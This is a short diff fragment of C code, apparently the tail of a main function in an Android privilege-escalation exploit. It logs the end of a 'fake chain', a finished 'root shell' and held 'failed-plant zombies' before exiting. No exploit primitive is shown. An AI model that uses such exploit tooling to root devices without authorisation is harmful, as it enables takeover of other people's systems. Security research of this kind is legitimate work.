+                /* Do not report completion for a launch that did not happen:
+                 * the runner keys its success on this exit status. */
+                logf("[!] am start failed; handoff incomplete\n");
+                return 1;
+            }
+        }
+        logf("[+] fake chain complete; exiting (reboot still recommended to "
+             "clear the boot-scoped driver state)\n");
+        return 0;
+    }
+    if (g_held)
+        park_forever("root shell finished; failed-plant zombies are held");
+    if (g_diag)
+        logf("[+] diag run complete\n");
+    logf("[+] done\n");
+    return 0;
+}
